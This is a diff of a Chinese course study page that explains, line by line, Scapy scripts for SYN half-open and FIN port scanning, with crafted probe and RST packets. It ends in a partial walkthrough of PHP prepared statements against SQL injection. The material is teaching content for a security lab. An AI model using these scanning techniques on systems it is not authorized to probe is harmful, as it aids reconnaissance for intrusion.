@@ -5,7 +5,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <meta name="robots" content="noindex, nofollow">
   <meta name="description" content="网络攻防网站日程里所有读源码任务的关键行指南">
-  <title>读源码任务 · 关键行指南 | 网络攻防技术</title>
+  <title>读源码任务 · 逐行语法详解 | 网络攻防技术</title>
   <link rel="stylesheet" href="assets/daily.css">
   <link rel="stylesheet" href="assets/daily-widget.css">
   <link rel="stylesheet" href="assets/study-tools.css">
@@ -31,14 +31,14 @@
 
   <main class="daily-main source-main">
     <header class="today-hero source-hero">
-      <div class="today-kicker">SOURCE READING · 6 TASK GROUPS</div>
-      <h1><span class="today-day">源码阅读</span><span class="today-title">读源码任务 · 关键行指南</span></h1>
+      <div class="today-kicker">DEEP SOURCE READING · 6 TASK GROUPS</div>
+      <h1><span class="today-day">源码阅读</span><span class="today-title">读源码任务 · 逐行语法详解</span></h1>
       <div class="today-meta">
         <span class="today-chip">12/18 → 1/1</span>
         <span class="today-chip">6 组源码阅读任务</span>
         <span>所有行号可直达 GitHub</span>
       </div>
-      <p class="source-lead">这一页把网站日程里明确要求“读源码”的 6 个任务串成同一条阅读路线：每个文件先看哪几行、这段在做什么、看完要能回答什么。先看关键段，再回去连着读；不用第一遍就逐行啃完。</p>
+      <p class="source-lead">这一页把网站日程里明确要求“读源码”的 6 个任务逐段拆开：每条关键行都给出语法结构、逐个参数的含义、这里为什么取这个值；再配一段“读完要能说”的复习结论。文件下面先看逐行详解，GitHub 行号速览收在折叠区。</p>
       <div class="source-actions">
         <a class="source-btn source-btn-primary" href="https://github.com/syc13901-cyber/network-attack-and-defense" target="_blank" rel="noopener">打开实验源代码仓库 ↗</a>
         <a class="source-btn" href="library.html#drills">计算与代码阅读专项</a>
@@ -64,6 +64,143 @@
   </div>
   <p class="source-group-lead">先读文件头的响应表，再依次看“构造探测包 → 判断响应标志 → 返回端口状态”。环境适配、网卡选择、AsyncSniffer 兜底可以略读。</p>
   
+<div class="deep-section">
+  <h3 class="deep-title">逐行语法 / 参数拆解</h3>
+  <p class="deep-intro">把这里的函数调用、变量和常量拆开看：谁在发，发什么，每个参数控制哪一位，为什么取那个值。先记住 TCP 标志位；后面看到 <code>flags=</code> 就能直接换算。</p>
+  <div class="sr-table-wrap"><table class="sr-param-table sr-flags-table"><thead><tr><th>TCP 标志</th><th>十六进制位</th><th>Scapy 字符串</th><th>记住它</th></tr></thead><tbody><tr><td>FIN</td><td><code>0x01</code></td><td><code>"F"</code></td><td>结束连接（或 FIN 扫描的探测位）</td></tr><tr><td>SYN</td><td><code>0x02</code></td><td><code>"S"</code></td><td>同步/建立连接；SYN 扫描只置它</td></tr><tr><td>RST</td><td><code>0x04</code></td><td><code>"R"</code></td><td>重置连接；关闭端口的响应</td></tr><tr><td>PSH</td><td><code>0x08</code></td><td><code>"P"</code></td><td>尽快把数据交给上层</td></tr><tr><td>ACK</td><td><code>0x10</code></td><td><code>"A"</code></td><td>确认号有效</td></tr><tr><td>URG</td><td><code>0x20</code></td><td><code>"U"</code></td><td>紧急指针有效</td></tr></tbody></table></div><p class="deep-small">所以 <code>flags="S"</code> = 仅有 SYN；<code>flags="F"</code> = 仅有 FIN；<code>flags="R"</code> = 仅有 RST；<code>flags="PA"</code> = PSH+ACK。Scapy 会把几个字符串合成一个位掩码：<code>SA</code> = 0x12，<code>RA</code> = 0x14。</p>
+
+  <h4 class="deep-h">01-S.py · <code>build_syn_packet()</code>（L133–147）</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab02-port-scanning/code/01-S.py 第 133–147 行"><pre><code><span class="sn"> 133</span>def build_syn_packet(dst_ip: str, dst_port: int, src_port: int):
+<span class="sn"> 134</span>    &quot;&quot;&quot;
+<span class="sn"> 135</span>    构造 TCP SYN 探测包。
+<span class="sn"> 136</span>
+<span class="sn"> 137</span>    flags=&quot;S&quot; 表示只设置 SYN 标志。
+<span class="sn"> 138</span>    增加 MSS 选项可以让报文更接近真实扫描工具（如 Nmap）的行为。
+<span class="sn"> 139</span>    &quot;&quot;&quot;
+<span class="sn"> 140</span>    return IP(dst=dst_ip) / TCP(
+<span class="sn"> 141</span>        sport=src_port,
+<span class="sn"> 142</span>        dport=dst_port,
+<span class="sn"> 143</span>        flags=&quot;S&quot;,
+<span class="sn"> 144</span>        seq=1000,
+<span class="sn"> 145</span>        window=1024,
+<span class="sn"> 146</span>        options=[(&quot;MSS&quot;, 1460)],
+<span class="sn"> 147</span>    )</code></pre></div>
+  <p class="deep-lead">这个函数只负责“造一个 SYN 探测包”，还不负责发送。Scapy 的对象可以像搭积木一样用 <code>/</code> 叠起来。</p>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>def build_syn_packet(dst_ip: str, dst_port: int, src_port: int):</code></td><td>函数签名：三个参数依次是目标 IP、目标端口、源端口。<code>: str</code>/<code>: int</code> 只是类型标注，不强制检查。</td><td>由 <code>syn_scan()</code> 传入：<code>dst_ip</code> 来自 DST_IP，<code>dst_port</code> 来自 DST_PORT，<code>src_port</code> 来自第 216 行的随机数。</td></tr><tr><td><code>IP(dst=dst_ip)</code></td><td>构造一个 IPv4 层。<code>dst=</code> 是关键字参数，设置目的地址；未写源地址时，Scapy 发送时会按路由选本机出接口地址。</td><td>默认 <code>DST_IP = "127.0.0.1"</code>（第 38 行）；本实验只扫本机回环。想扫别的授权目标才改它。</td></tr><tr><td><code>/</code></td><td>Scapy 的<strong>层叠运算符</strong>，不是除法：左边 IP、右边 TCP，返回一个 IP/TCP 包。</td><td>要让 TCP 段装在 IP 包里就必须这样叠层；仅写 TCP 不完整。</td></tr><tr><td><code>TCP(sport=src_port)</code></td><td><code>sport</code> = 源端口，即扫描机这一侧的端口。</td><td><code>src_port</code> 由第 216 行 <code>RandShort()</code> 随机给出。随机是为了像很多不同的探测连接，避免每次复用同一四元组；对单次探测而言，具体端口不是判断依据。</td></tr><tr><td><code>dport=dst_port</code></td><td><code>dport</code> = 目的端口，也就是要探测的目标端口。</td><td>函数参数，默认由 <code>DST_PORT = 8000</code>（第 39 行）传入；8000 是实验里临时 <code>http.server</code> 的端口，停止服务后可再扫 8000 做“同端口关/开”对照。</td></tr><tr><td><code>flags="S"</code></td><td>TCP <code>flags</code> 字段；字符串 <code>"S"</code> 只置 SYN 位（0x02）。</td><td>SYN 扫描的握手第一步只应发 SYN，等待目标回 SYN+ACK（开放）或 RST+ACK（关闭）。不能写 <code>"A"</code>、<code>"SA"</code> 或留空。</td></tr><tr><td><code>seq=1000</code></td><td>TCP 序列号（32 位），标记本段字节流起点。</td><td>实验的 SYN 探测不需要猜中谁的初始序列号，也不继续第三次握手；用一个固定整数即可。它不是协议规定“必须是 1000”，任何 0–0xffffffff 都可以；真实客户端会随机生成 ISN。</td></tr><tr><td><code>window=1024</code></td><td>TCP 接收窗口大小（16 位字段），表示本端愿意接收多少字节。</td><td>代码只探测端口，不接收应用数据；这里填一个普通值让包头看起来正常。不是服务端判断开放的依据。</td></tr><tr><td><code>options=[("MSS", 1460)]</code></td><td>TCP 选项列表；每个选项是一个 <code>(名字, 值)</code> 元组。MSS = Maximum Segment Size（最大段大小），1460 表示约 1500 MTU − 20 IP 头 − 20 TCP 头。</td><td>为了让 SYN 更像正常主机/Nmap 的 SYN 报文；判断端口只需 responses 的 flags，这个选项被删掉也不影响逻辑。</td></tr><tr><td><code>return IP(...) / TCP(...)</code></td><td>返回构造好的包对象，类型是 Scapy 的 IP/TCP 包。<code>return</code> 把结果交给调用者。</td><td>第 218 行 <code>syn_pkt = build_syn_packet(...)</code> 保存它，后面由 <code>sr1()</code> 或 <code>send()</code> 发送。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>源码里这些值的来历：</strong>第 38–40 行 <code>DST_IP="127.0.0.1"</code>、<code>DST_PORT=8000</code>、<code>TIMEOUT=3</code> 是默认测试参数；第 216 行 <code>src_port = int(RandShort())</code> 产生随机源端口。第 133–147 行这个函数不判断端口状态，它只是构造包。</p>
+
+  <h4 class="deep-h">01-S.py · <code>is_syn_ack()</code> / <code>is_rst_ack()</code>（L244–251）</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab02-port-scanning/code/01-S.py 第 244–251 行"><pre><code><span class="sn"> 244</span>def is_syn_ack(flags) -&gt; bool:
+<span class="sn"> 245</span>    &quot;&quot;&quot;判断是否为 SYN+ACK。&quot;&quot;&quot;
+<span class="sn"> 246</span>    return flags == 0x12 or str(flags) == &quot;SA&quot;
+<span class="sn"> 247</span>
+<span class="sn"> 248</span>
+<span class="sn"> 249</span>def is_rst_ack(flags) -&gt; bool:
+<span class="sn"> 250</span>    &quot;&quot;&quot;判断是否为 RST+ACK。&quot;&quot;&quot;
+<span class="sn"> 251</span>    return flags == 0x14 or str(flags) == &quot;RA&quot;</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>flags == 0x12</code></td><td>把响应的 TCP flags 位掩码与 0x12 比。0x12 = 0x10(ACK) + 0x02(SYN)。</td><td>说明响应恰好是 SYN+ACK：目标在“同意建立连接”的第二步。</td></tr><tr><td><code>str(flags) == "SA"</code></td><td>Scapy 的 FlagValue 转字符串会显示为标志名缩写，SA 就是 SYN+ACK。</td><td>用两种写法是为了适配 Scapy 版本的表示；逻辑上等价于检查 0x12。</td></tr><tr><td><code>flags == 0x14</code></td><td>0x14 = 0x10(ACK) + 0x04(RST)。</td><td>RST+ACK 是关闭端口的典型响应；不是“主机没存活”。</td></tr><tr><td><code>str(flags) == "RA"</code></td><td>同一响应的文字标志名；R = RST，A = ACK。</td><td>与 0x14 等价，冗余但方便读。</td></tr><tr><td><code>-> bool</code></td><td>函数返回布尔值：True 表示满足这个标志组合。</td><td>给后面的 <code>if is_syn_ack(flags):</code> 当条件用。</td></tr></tbody></table></div>
+  <p class="deep-note">为什么用十六进制？方便看“位”：<code>0x10 | 0x02 = 0x12</code>。如果同时收到 SYN+RST（不常见）就不等于 0x12，也不会被误判。完整位表见本组最上方的 TCP flags 表。</p>
+
+  <h4 class="deep-h">01-S.py · <code>judge_result()</code>（L254–281）</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab02-port-scanning/code/01-S.py 第 254–281 行"><pre><code><span class="sn"> 254</span>def judge_result(resp, dst_ip: str, dst_port: int, src_port: int) -&gt; str:
+<span class="sn"> 255</span>    &quot;&quot;&quot;
+<span class="sn"> 256</span>    根据响应标志位判断端口状态，并在开放时发送 RST。
+<span class="sn"> 257</span>    &quot;&quot;&quot;
+<span class="sn"> 258</span>    if resp is None:
+<span class="sn"> 259</span>        return &quot;Open|Filtered&quot;
+<span class="sn"> 260</span>
+<span class="sn"> 261</span>    if not resp.haslayer(TCP):
+<span class="sn"> 262</span>        print(f&quot;[*] 非 TCP 响应 : {resp.summary()}&quot;)
+<span class="sn"> 263</span>        return &quot;Filtered&quot;
+<span class="sn"> 264</span>
+<span class="sn"> 265</span>    flags = resp.getlayer(TCP).flags
+<span class="sn"> 266</span>    print(f&quot;[*] 响应标志 : {flags}&quot;)
+<span class="sn"> 267</span>
+<span class="sn"> 268</span>    if is_syn_ack(flags):
+<span class="sn"> 269</span>        # 半开扫描：确认开放后立刻 RST，不建立完整连接
+<span class="sn"> 270</span>        rst_pkt = IP(dst=dst_ip) / TCP(
+<span class="sn"> 271</span>            sport=src_port,
+<span class="sn"> 272</span>            dport=dst_port,
+<span class="sn"> 273</span>            flags=&quot;R&quot;,
+<span class="sn"> 274</span>        )
+<span class="sn"> 275</span>        send(rst_pkt, verbose=0)
+<span class="sn"> 276</span>        return &quot;Open&quot;
+<span class="sn"> 277</span>
+<span class="sn"> 278</span>    if is_rst_ack(flags):
+<span class="sn"> 279</span>        return &quot;Closed&quot;
+<span class="sn"> 280</span>
+<span class="sn"> 281</span>    return f&quot;Unexpected({flags})&quot;</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>if resp is None:</code></td><td><code>resp</code> 是收到并解析出的包；<code>None</code> 表示 <code>sr1()</code> 在 timeout 内没收到响应。</td><td>没收到响应既可能是真实无响应，也可能是被防火墙丢弃或探测包没送到，所以不能判 Open。代码返回 <code>Open|Filtered</code>。</td></tr><tr><td><code>return "Open|Filtered"</code></td><td>字符串结果。<code>|</code> 是结果名的一部分，表示“开放或被过滤，无法区分”。</td><td>FIN/Null/Xmas 的常规结论；但注意：对于 SYN 扫描，你的 Q1 表写无响应 = <code>Filtered</code>，考试按 Q1。此处代码是演示脚本的简化。</td></tr><tr><td><code>if not resp.haslayer(TCP):</code></td><td><code>haslayer(TCP)</code> 查整包有没有 TCP 层；<code>not</code> 取反。</td><td>如果回来的是 ICMP 之类的非 TCP 包，不能按 TCP flags 判断，代码就返回 <code>Filtered</code>。</td></tr><tr><td><code>flags = resp.getlayer(TCP).flags</code></td><td><code>getlayer(TCP)</code> 取 TCP 层对象，再读它的 <code>flags</code> 字段。</td><td>拿到实际响应标志，交给后面的两个 <code>is_...</code> 函数比较。</td></tr><tr><td><code>if is_syn_ack(flags):</code></td><td>条件：响应是 SYN+ACK。</td><td>意味着目标在该端口上处于监听/允许连接状态，所以端口开放。</td></tr><tr><td><code>IP(dst=dst_ip) / TCP(sport=src_port, dport=dst_port, flags="R")</code></td><td>构造一个 RST 包：目的 IP 原目标，源端口仍用刚才探测的 sport，目的端口仍是 dport，flags 只置 RST。</td><td>四元组要和刚才 SYN 的源端口/目的 IP/目的端口一致，目标才会把这个 RST 视为同一次握手；发 RST 是为了中止握手、不完成第三次 ACK。</td></tr><tr><td><code>send(rst_pkt, verbose=0)</code></td><td><code>send()</code> 发三层包；<code>verbose=0</code> 关闭 Scapy 的逐包输出。</td><td>收到 SYN+ACK 后立即发，不等应用数据；这就是“半开”。</td></tr><tr><td><code>if is_rst_ack(flags):</code> → <code>return "Closed"</code></td><td>条件：响应是 RST+ACK。</td><td>目标明确拒绝该端口，所以端口关闭。</td></tr><tr><td><code>return f"Unexpected({flags})"</code></td><td>f-string 把 flags 的值嵌进返回字符串；这是兜底分支。</td><td>收到既非 SYN+ACK 也非 RST+ACK 的异常响应时，不硬判，报告 Unexpected。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>“半开”在哪里发生？</strong>在 <code>is_syn_ack(flags)</code> 的分支里：只要看到 SYN+ACK，脚本就 <code>send(rst_pkt)</code> 并返回 Open，不会发第三次握手的 ACK。因此服务端没有完成连接，应用层没有 <code>accept()</code> 到数据。需要 raw socket 是因为要自定义 flag 字段并伪造 RST。</p>
+
+  <h4 class="deep-h">01-S.py · 收发调用 <code>sr1()</code>（L150–163，常用片段）</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab02-port-scanning/code/01-S.py 第 150–163 行"><pre><code><span class="sn"> 150</span>def recv_by_sr1(syn_pkt, timeout: int):
+<span class="sn"> 151</span>    &quot;&quot;&quot;
+<span class="sn"> 152</span>    方式一：经典 sr1（一发一收）。
+<span class="sn"> 153</span>
+<span class="sn"> 154</span>    在原生 Linux / Windows 上通常更简单；
+<span class="sn"> 155</span>    在 WSL 回环上可能收不到应答，需要换方式二。
+<span class="sn"> 156</span>    &quot;&quot;&quot;
+<span class="sn"> 157</span>    try:
+<span class="sn"> 158</span>        return sr1(syn_pkt, timeout=timeout, verbose=0)
+<span class="sn"> 159</span>    except PermissionError:
+<span class="sn"> 160</span>        raise
+<span class="sn"> 161</span>    except Exception as exc:
+<span class="sn"> 162</span>        print(f&quot;[!] sr1 失败: {exc}&quot;)
+<span class="sn"> 163</span>        return None</code></pre></div>
+  <p class="deep-lead"><code>sr1(pkt, timeout=..., verbose=0)</code> 的 <code>sr</code> = send &amp; receive，<code>1</code> = 只取第一个响应。它发送三层包并返回一个解析后的响应包；超时返回 <code>None</code>。</p>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>syn_pkt</code></td><td>要发送的包对象（第 218 行构造的 IP/TCP 包）。</td><td>调用 <code>sr1()</code> 才会真正发出；之前只是纯构造。</td></tr><tr><td><code>timeout=timeout</code></td><td>等待时间（秒）。这里的函数参数默认 3；调用时传 <code>TIMEOUT</code>（第 40 行）。</td><td>3 秒是实验默认值；超时须大于网络往返时间。太短会把正常延迟误判为无响应。</td></tr><tr><td><code>verbose=0</code></td><td>Scapy 是否打印额外收发信息；0 表示安静。</td><td>脚本自己打印结果，不希望 Scapy 命令行输出干扰；不改变网络行为。</td></tr><tr><td><code>return sr1(...)</code></td><td>返回响应的包对象或 None。</td><td>交给 <code>judge_result()</code> 的 <code>resp</code>；后面用 <code>haslayer()</code>/<code>getlayer()</code> 取 TCP 层。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">02-F.py · <code>build_fin_packet()</code>（L111–119）</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab02-port-scanning/code/02-F.py 第 111–119 行"><pre><code><span class="sn"> 111</span>def build_fin_packet(dst_ip: str, dst_port: int, src_port: int):
+<span class="sn"> 112</span>    # 只置 FIN 标志位
+<span class="sn"> 113</span>    flags = &quot;F&quot;
+<span class="sn"> 114</span>
+<span class="sn"> 115</span>    return IP(dst=dst_ip) / TCP(
+<span class="sn"> 116</span>        sport=src_port,
+<span class="sn"> 117</span>        dport=dst_port,
+<span class="sn"> 118</span>        flags=flags,
+<span class="sn"> 119</span>    )</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>flags = "F"</code></td><td>把局部变量 <code>flags</code> 设为字符串 "F"，即 FIN 位（0x01）。下一行 <code>TCP(..., flags=flags)</code> 使用它。</td><td>FIN 扫描要发送的探测位置；若写 <code>"S"</code> 就变成 SYN 扫描，若写 <code>""</code> 是 NULL 扫描，<code>"FPU"</code> 是 Xmas 扫描。</td></tr><tr><td><code>IP(dst=dst_ip)</code></td><td>IPv4 层，目的地址来自参数 <code>dst_ip</code>（默认 127.0.0.1）。</td><td>与 SYN 扫描相同，目标由 DST_IP 决定。</td></tr><tr><td><code>TCP(sport=src_port, dport=dst_port, flags=flags)</code></td><td>源端口、目的端口、标志位分别为参数 sport/dport 和刚设的 flags。FIN 扫描不设置 seq/window/MSS。</td><td><code>src_port</code> 是第 174 行随机生成的临时端口；<code>dport</code> 是探测的目标端口。不设 seq 时用 Scapy 默认 0；对 FIN 探测而言只取决于 flags，不靠 seq 猜。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">02-F.py · <code>is_rst_ack()</code>（L197–205）</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab02-port-scanning/code/02-F.py 第 197–205 行"><pre><code><span class="sn"> 197</span>def is_rst_ack(flags) -&gt; bool:
+<span class="sn"> 198</span>    &quot;&quot;&quot;
+<span class="sn"> 199</span>    判断响应是否为 RST（含 RST+ACK）。
+<span class="sn"> 200</span>
+<span class="sn"> 201</span>    RFC 793 规定：FIN 探测收到 RST 即说明端口关闭。
+<span class="sn"> 202</span>    Windows 对关闭端口通常回 RST+ACK（显示为 &quot;RA&quot;），但也可能只回 RST（&quot;R&quot;），
+<span class="sn"> 203</span>    因此这里按 RST 标志位（0x04）判断，比只匹配 &quot;RA&quot; 更稳妥。
+<span class="sn"> 204</span>    &quot;&quot;&quot;
+<span class="sn"> 205</span>    return bool(int(flags) &amp; 0x04)</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>int(flags)</code></td><td>把 Scapy 的 FlagValue 转成整数位掩码；比如 RST+ACK 会变成 0x14。</td><td>先转 int 才能做按位运算。</td></tr><tr><td><code>&amp; 0x04</code></td><td><code>&amp;</code> 是按位与：只检查第 2 位（RST）有没有置位。0x04 的二进制是 0000 0100。</td><td>R（0x04）和 RST+ACK（0x14）都含这个位，所以这一写法比只匹配 <code>"RA"</code> 更全面。Windows 可能只回 RST（没有 ACK）。</td></tr><tr><td><code>bool(...)</code></td><td>非 0 结果转 True，0 转 False；函数的 bool 返回值。</td><td><code>if is_rst_ack(flags):</code> 的条件判断。</td></tr><tr><td><code>return bool(int(flags) &amp; 0x04)</code></td><td>整体含义：响应的 flags 只要含 RST 位就返回 True。</td><td>为什么不用 == 0x14？Windows 有的响应只有 RST；只要 RST 就足以说明“关闭”。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">02-F.py · <code>judge_result()</code>（L208–227）</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab02-port-scanning/code/02-F.py 第 208–227 行"><pre><code><span class="sn"> 208</span>def judge_result(resp) -&gt; str:
+<span class="sn"> 209</span>    &quot;&quot;&quot;
+<span class="sn"> 210</span>    FIN 扫描结果判断：
+<span class="sn"> 211</span>      - 无响应     =&gt; Open|Filtered
+<span class="sn"> 212</span>      - RST/ACK    =&gt; Closed
+<span class="sn"> 213</span>    &quot;&quot;&quot;
+<span class="sn"> 214</span>    if resp is None:
+<span class="sn"> 215</span>        return &quot;Open|Filtered&quot;
+<span class="sn"> 216</span>
+<span class="sn"> 217</span>    if not resp.haslayer(TCP):
+<span class="sn"> 218</span>        print(f&quot;[*] 非 TCP 响应 : {resp.summary()}&quot;)
+<span class="sn"> 219</span>        return &quot;Filtered&quot;
+<span class="sn"> 220</span>
+<span class="sn"> 221</span>    flags = resp.getlayer(TCP).flags
+<span class="sn"> 222</span>    print(f&quot;[*] 响应标志 : {flags}&quot;)
+<span class="sn"> 223</span>
+<span class="sn"> 224</span>    if is_rst_ack(flags):
+<span class="sn"> 225</span>        return &quot;Closed&quot;
+<span class="sn"> 226</span>
+<span class="sn"> 227</span>    return f&quot;Unexpected({flags})&quot;</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>if resp is None:</code></td><td>没收到响应（sr1 超时）。</td><td>按 RFC，开放的 Linux 端口收到 FIN 不回复，但防火墙也可能静默丢包，因此只能是 <code>Open|Filtered</code>，不能下结论 Open。</td></tr><tr><td><code>return "Open|Filtered"</code></td><td>字符串结果，含义是“开放或被过滤，二者无法区分”。</td><td>这里用竖线是结果名称的一部分；不要解释成“开放并过滤”。</td></tr><tr><td><code>if not resp.haslayer(TCP):</code></td><td>没有 TCP 层（例如 ICMP 响应）。</td><td>无法用 TCP flags 判断，返回 <code>"Filtered"</code>。</td></tr><tr><td><code>flags = resp.getlayer(TCP).flags</code></td><td>取响应 TCP 层的 flags 字段。</td><td>给 <code>is_rst_ack(flags)</code> 检查 RST 位。</td></tr><tr><td><code>if is_rst_ack(flags):</code> → <code>return "Closed"</code></td><td>响应中含有 RST 位（通常 RST+ACK）。</td><td>收到 RST 说明目标对 FIN 探测拒绝或关闭端口。</td></tr><tr><td><code>return f"Unexpected({flags})"</code></td><td>其他响应（比如 SYN+ACK）不按 FIN 预期，返回可打印的 Unexpected。</td><td>防止把非预期响应误当成 Closed/Open。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>为什么 FIN 不能报告为 Open：</strong>无响应 = 开放或被过滤，两者在报文层面无法区分。Linux 的开放端口按 RFC 忽略 FIN；Windows 的协议栈却会对开放端口也回 RST（所以同样脚本在 Windows 被判 Closed）。这不是 <code>02-F.py</code> 算错，而是目标协议栈不同。实验里的结论按目标系统记录：Linux 开放 → 无响应 → Open|Filtered，Linux 关闭 → RST → Closed；Windows 两者都可能回 RST → 判 Closed。</p>
+</div>
+
+  <details class="source-quick-details"><summary>GitHub 行号速览（点击展开）</summary>
 <article class="source-file">
   <div class="source-file-head">
     <h3><a href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab02-port-scanning/code/01-S.py" target="_blank" rel="noopener">01-S.py</a></h3>
@@ -81,7 +218,7 @@
   <p class="source-file-lead">FIN 扫描的发包判断比 SYN 少，关键在“无响应只能算 Open|Filtered”和 Windows 与 RFC 793 的差异。</p>
   <ul class="source-lines"><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab02-port-scanning/code/02-F.py#L3-L21" target="_blank" rel="noopener">L3–21</a><strong>文件头：FIN 的结论与限制</strong>：FIN 扫描只会把关闭端口判为 <code>Closed</code>；开放端口和防火墙静默丢弃都表现为无响应，所以结果是 <code>Open|Filtered</code>。文件头也写明 Windows 不一定遵循 RFC 793。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab02-port-scanning/code/02-F.py#L111-L119" target="_blank" rel="noopener">L111–119</a><strong>构造 FIN 探测包</strong>：<code>flags = "F"</code> 是本文最关键的填空；然后用 <code>IP(dst=...) / TCP(sport=..., dport=..., flags=flags)</code> 发出。FIN 只置 FIN 位（0x01），不要误写成 Scapy 默认的 <code>"S"</code>。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab02-port-scanning/code/02-F.py#L197-L205" target="_blank" rel="noopener">L197–205</a><strong>判断 RST：只看 RST 位</strong>：<code>bool(int(flags) &amp; 0x04)</code>：只要有 RST 位就认为关闭，RST 或 RST+ACK 都接受。这比只匹配字符串 "RA" 更稳，因为 Windows 可能只回 RST。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab02-port-scanning/code/02-F.py#L208-L227" target="_blank" rel="noopener">L208–227</a><strong>核心判断：开放不能确定</strong>：<code>resp is None</code> → <code>Open|Filtered</code>；收到 RST → <code>Closed</code>；其他非 TCP 响应 → <code>Filtered</code>。所以它不能写出“Received no response → Open”这种结论。</li></ul>
   <div class="source-take"><strong>读完要能说：</strong>FIN 的开放端口无响应 → Open|Filtered，关闭端口 → RST → Closed；Windows 对开放端口也可能回 RST，所以判成 Closed，这是协议栈差异，不是脚本 bug。</div>
-</article>
+</article></details>
   <div class="source-exam"><strong>读完要能说：</strong>必背：SYN 扫描发送 SYN，SYN+ACK→开放（随即发 RST），RST+ACK→关闭；FIN 扫描发送 FIN，RST→关闭，无响应→Open|Filtered。只有 SYN 能明确判断开放。Windows 对 FIN 探开放端口也回 RST，会判成 Closed，是协议栈差异。</div>
   <div class="source-day-link"><a href="index.html?date=2026-12-18">打开这一天的学习计划 ↗</a></div>
 </section>
@@ -95,6 +232,51 @@
   </div>
   <p class="source-group-lead">12/20 的任务直接点名 Prepared Statement PHP 代码。先看修复版，再回头对照漏洞版的 SQL 字符串插值。</p>
   
+<div class="deep-section">
+  <h3 class="deep-title">逐行语法 / 参数拆解</h3>
+  <p class="deep-intro">PHP 读代码先认五种符号：<code>$x</code> 是变量；<code>$_GET['x']</code> 取 URL 查询参数；<code>$obj-&gt;method()</code> 调对象方法；双引号字符串会展开变量（漏洞来源）；<code>?</code> 是 Prepared Statement 的占位符（修复关键）。</p>
+
+  <h4 class="deep-h">修复版 <code>defense/unsafe.php</code> · 第 28–30 行：取输入并哈希</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab04-sql-injection/code/Labsetup/image_www/Code/defense/unsafe.php 第 28–30 行"><pre><code><span class="sn">  28</span>$input_uname = $_GET[&#x27;username&#x27;];
+<span class="sn">  29</span>$input_pwd = $_GET[&#x27;Password&#x27;];
+<span class="sn">  30</span>$hashed_pwd = sha1($input_pwd);</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>$_GET['username']</code></td><td>超全局数组 <code>$_GET</code> 保存 URL 查询字符串的参数；<code>['username']</code> 取键为 username 的值，也就是登录 HTTP 请求里的用户名。</td><td>本实验登录表单用 GET 提交，所以从 <code>$_GET</code> 取。若表单是 POST，就应该从 <code>$_POST</code> 取。值来自请求，永远不可信。</td></tr><tr><td><code>$input_uname = ...</code></td><td>把取到的用户名赋给变量 <code>$input_uname</code>，供后面绑定参数使用。</td><td>变量名只是记号：<code>input_uname</code> = input username。</td></tr><tr><td><code>$_GET['Password']</code></td><td>取 HTTP 请求传来的原始口令，键名大小写是数据库/代码约定。</td><td><code>Password</code> 首字母大写是原实验表单字段名。</td></tr><tr><td><code>sha1($input_pwd)</code></td><td><code>sha1()</code> 计算 SHA-1 哈希，返回 40 位十六进制字符串。</td><td>实验数据库里的 Password 列保存的是 SHA-1(密码) 而不是明文，所以查询前要先把输入转换成同样的哈希。SHA-1 是哈希不是加密，也不应该当现代密码存储方案。</td></tr><tr><td><code>$hashed_pwd = ...</code></td><td>把哈希后的口令存入变量，随后作为 Prepared Statement 的第二个参数。</td><td>与后面的 <code>WHERE Password = ?</code> 对应；不能把 <code>$input_pwd</code> 直接传进去。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">修复版 <code>defense/unsafe.php</code> · 第 36–46 行：Prepared Statement 全流程</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab04-sql-injection/code/Labsetup/image_www/Code/defense/unsafe.php 第 36–46 行"><pre><code><span class="sn">  36</span>$stmt = $conn-&gt;prepare(
+<span class="sn">  37</span>  &quot;SELECT id, name, eid, salary, ssn
+<span class="sn">  38</span>   FROM credential
+<span class="sn">  39</span>   WHERE name = ? AND Password = ?&quot;
+<span class="sn">  40</span>);
+<span class="sn">  41</span>
